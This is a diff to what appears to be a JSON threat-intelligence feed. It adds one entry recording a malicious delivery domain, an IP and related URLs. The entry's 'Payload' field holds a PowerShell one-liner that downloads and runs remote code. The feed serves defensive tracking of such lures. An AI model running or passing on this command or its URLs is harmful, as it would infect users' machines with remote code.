@@ -489,5 +489,31 @@
     ],
     "ReportId": "cmx2x88n00vor0omlqb3alvqx",
     "ScannedAt": "2026-11-30T07:02:51.147000+00:00"
+  },
+  {
+    "UrlDomain": "mail.haltonmalayalees.org",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "162.241.219.101"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/94bc8b5c60e1af81",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=2460581feb1b93e0e60609fb54e6a75d37314e296e1c2afd&amp;_v=29933764",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/94bc8b5c60e1af81'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/94bc8b5c60e1af81"
+    ],
+    "ReportId": "cmx2zgs2t0w230omlo6lvut9c",
+    "ScannedAt": "2026-11-30T08:05:28.797000+00:00"
   }
 ]
